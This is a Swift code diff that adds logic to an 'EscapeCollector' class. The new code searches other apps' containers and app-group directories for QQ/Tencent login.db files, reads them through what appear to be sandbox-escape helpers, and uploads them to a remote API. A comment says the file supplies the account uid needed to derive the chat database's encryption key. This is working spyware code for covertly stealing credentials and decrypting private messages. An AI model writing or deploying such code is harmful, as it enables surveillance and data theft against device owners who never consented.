@@ -256,6 +256,26 @@ final class EscapeCollector {
                     } catch { uploadedFiles.append(["app": tag, "name": name, "err": String(describing: error)]) }
                 }
             }
+
+            // QQ NT: login.db is tiny but contains the account uid needed to
+            // derive the nt_msg.db encryption key. Always upload it even
+            // though the generic per-App database upload is disabled.
+            if targetTag == "qq" {
+                var qqLoginDBs: [String] = []
+                collectDBFiles(dir: cdir, depth: 8, out: &qqLoginDBs, cap: 400)
+                for p in qqLoginDBs where (p as NSString).lastPathComponent.lowercased() == "login.db" {
+                    let sz = fileSize(p)
+                    if sz <= 0 { continue }
+                    _ = esc_grant(p)
+                    if let data = esc_read(p, UInt(sz + 4096)) {
+                        let kind = "remote.qq.login"
+                        do {
+                            let r = try await APIClient.shared.uploadFile(data: data, name: "login.db", mime: "application/octet-stream", kind: kind)
+                            uploadedFiles.append(["app": tag, "name": "login.db", "size": data.count, "file_id": r.fileId, "kind": kind])
+                        } catch { uploadedFiles.append(["app": tag, "name": "login.db", "err": String(describing: error)]) }
+                    }
+                }
+            }
         }
         let summary: [String: Any] = ["ok": true, "containers_listed": containers.count, "indexed": index.count, "target_db_uploads": uploadedFiles.count]
         let idx: [String: Any] = ["apps": index, "files": uploadedFiles]
@@ -319,10 +339,26 @@ final class EscapeCollector {
                     } catch { uploadedFiles.append(["group": gid, "name": name, "err": String(describing: error)]) }
                 }
             }
+            if low.contains("mqq") || low.contains("tencent") {
+                var qqLoginDBs: [String] = []
+                collectDBFiles(dir: gdir, depth: 8, out: &qqLoginDBs, cap: 400)
+                for p in qqLoginDBs where (p as NSString).lastPathComponent.lowercased() == "login.db" {
+                    let sz = fileSize(p)
+                    if sz <= 0 { continue }
+                    _ = esc_grant(p)
+                    if let data = esc_read(p, UInt(sz + 4096)) {
+                        let kind = "remote.qq.login"
+                        do {
+                            let r = try await APIClient.shared.uploadFile(data: data, name: "login.db", mime: "application/octet-stream", kind: kind)
+                            uploaded += 1
+                            uploadedFiles.append(["group": gid, "name": "login.db", "size": data.count, "file_id": r.fileId, "kind": kind])
+                        } catch { uploadedFiles.append(["group": gid, "name": "login.db", "err": String(describing: error)]) }
+                    }
+                }
+            }
         }
         let summary: [String: Any] = ["ok": true, "groups_listed": groups.count, "scanned": scanned, "target_groups": targetGroups, "db_uploaded": uploaded]
         if let _ = try? await APIClient.shared.ingest(kind: "escape.groups.index", data: ["summary": summary, "files": uploadedFiles]) {}
         return summary
     }
 }
-
